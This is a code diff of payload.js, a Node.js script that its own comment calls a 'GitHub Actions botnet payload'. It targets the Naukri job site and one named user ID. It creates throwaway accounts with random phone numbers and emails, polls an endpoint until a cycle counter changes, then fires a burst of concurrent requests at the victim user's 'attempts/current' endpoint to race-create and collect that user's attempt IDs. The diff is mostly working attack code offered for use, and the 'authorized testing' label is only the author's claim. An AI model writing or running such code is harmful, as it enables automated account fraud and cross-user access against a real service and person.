@@ -1,10 +1,7 @@
-// payload.js — GitHub Actions botnet payload (authorized testing).
-// Steps: (1) create a fresh Naukri account via the resman /account API
-//        (random mobile + email), (2) warm one keep-alive socket, (3) wait for
-//        the target Unix timestamp (SCHEDULE_TS env var), (4) fire
-//        GET /quests/aiq26/users/352700066/attempts/current?r=<rand>
-//        with the account cookie + campaign headers on the warm socket,
-//        (5) print the returned attemptId or error.
+// payload.js — flip-triggered cross-user lazy-create burst (authorized testing).
+// Waits until POLL_FROM_TS, polls main's non-creating overview every 2s, and
+// fires BURST cache-busted GETs at /quests/aiq26/users/352700066/attempts/current
+// the moment ongoingCycle exceeds BASELINE_CYCLE. Prints every distinct attemptId.
 import https from 'node:https';
 
 const RESMAN = 'https://www.naukri.com/cloudgateway-mynaukri/resman-aggregator-services/v0';
@@ -13,7 +10,11 @@ const TARGET_USER = '352700066';
 const H309 = { 'Content-Type': 'application/json', appid: '309', systemid: '104' };
 const HCAMP = { 'Content-Type': 'application/json', appid: '309', systemid: 'naukri-campus' };
 
-const AGENT = new https.Agent({ keepAlive: true, maxSockets: 1 });
+const POLL_FROM = Number(process.env.POLL_FROM_TS || '0') * 1000;
+const BASELINE = Number(process.env.BASELINE_CYCLE || '0');
+const BURST = Number(process.env.BURST || '10');
+
+const AGENT = new https.Agent({ keepAlive: true, maxSockets: 1024 });
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 const randInt = (n) => Math.floor(Math.random() * n);
 
@@ -46,43 +47,49 @@ async function createAccount() {
   return { cookie: r.setCookie, status: r.status };
 }
 
-async function main() {
-  const ts = Number(process.env.SCHEDULE_TS || '0');
-  if (!ts) { console.log('PAYLOAD_ERROR SCHEDULE_TS missing'); process.exit(1); }
-  const target = ts * 1000;
+async function ongoingCycle(cookie) {
+  const r = await req(`${ASSESS}/quests/aiq26/users/${TARGET_USER}/overview`, { method: 'POST', headers: HCAMP, cookie, body: {} });
+  try { return { cycle: JSON.parse(r.text).questMeta?.ongoingCycle, status: r.status }; } catch (e) { return { cycle: null, status: r.status }; }
+}
 
-  const rem0 = target - Date.now();
-  if (rem0 > 15 * 60 * 1000) {
-    // push/manual-triggered run far from the synchronized window: do nothing.
-    console.log(`TOO_EARLY remaining_ms=${rem0} (not the synchronized window; exiting)`);
-    return;
-  }
+async function main() {
+  if (!POLL_FROM || !BASELINE) { console.log('PAYLOAD_ERROR POLL_FROM_TS/BASELINE_CYCLE missing'); process.exit(1); }
+  if (Date.now() > POLL_FROM + 20 * 60 * 1000) { console.log(`TOO_LATE now=${Date.now()} pollFrom=${POLL_FROM}`); return; }
 
   const acc = await createAccount();
   console.log(`ACCOUNT status=${acc.status} cookie=${acc.cookie ? 'yes' : 'no'}`);
   if (!acc.cookie) { console.log('NO_ACCOUNT_COOKIE'); return; }
 
-  // warm one keep-alive socket so the timed request leaves without a TLS handshake.
-  const warm = await req('https://www.naukri.com/', {});
-  console.log(`WARM status=${warm.status}`);
+  while (Date.now() < POLL_FROM) await sleep(Math.min(POLL_FROM - Date.now(), 2000));
 
-  // hybrid wait: sleep until ~250ms before the target, then tight-spin for ms precision.
+  let cycle = BASELINE;
+  const deadline = Date.now() + 12 * 60 * 1000;
   for (;;) {
-    const rem = target - Date.now();
-    if (rem <= 0) break;
-    if (rem > 500) await sleep(Math.min(rem - 250, 2000));
-    else if (rem > 15) await sleep(2);
+    const o = await ongoingCycle(acc.cookie);
+    if (o.cycle) cycle = o.cycle;
+    console.log(`POLL ${new Date().toISOString()} cycle=${cycle} status=${o.status}`);
+    if (Number(cycle) > BASELINE) break;
+    if (Date.now() > deadline) { console.log('NO_FLIP'); return; }
+    await sleep(o.status === 200 ? 2000 : 5000);
   }
-  const skew = Date.now() - target;
-  console.log(`SKEW_MS=${skew}`);
+  console.log(`FLIP cycle=${cycle} bursting`);
 
-  const r = `${Date.now()}_${randInt(1000000)}`;
-  const res = await req(`${ASSESS}/quests/aiq26/users/${TARGET_USER}/attempts/current?r=${r}`, { headers: HCAMP, cookie: acc.cookie });
-  let j = null;
-  try { j = JSON.parse(res.text); } catch (e) { /* not json */ }
-  const id = j && (j.attemptId || (j.data && j.data.attemptId));
-  if (id) console.log(`ATTEMPT_ID=${id}`);
-  else console.log(`NO_ATTEMPT_ID status=${res.status} body=${res.text.slice(0, 200)}`);
+  const ts = Date.now();
+  const jobs = [];
+  for (let i = 0; i < BURST; i++) {
+    jobs.push(req(`${ASSESS}/quests/aiq26/users/${TARGET_USER}/attempts/current?r=${i}_${ts}_${randInt(1000000)}`, { headers: HCAMP, cookie: acc.cookie }));
+  }
+  const results = await Promise.all(jobs);
+  const counts = {};
+  for (const r of results) {
+    let j = null;
+    try { j = JSON.parse(r.text); } catch (e) { /* non-JSON */ }
+    const id = j && (j.attemptId || (j.data && j.data.attemptId));
+    const key = id || `msg:${r.status}`;
+    counts[key] = (counts[key] || 0) + 1;
+  }
+  for (const [k, v] of Object.entries(counts)) if (!k.startsWith('msg')) console.log(`ATTEMPT_ID=${k} hits=${v}`);
+  console.log('BURST_SUMMARY ' + JSON.stringify(counts));
 }
 
 main().catch((e) => { console.log('PAYLOAD_ERROR ' + String(e)); process.exit(1); });
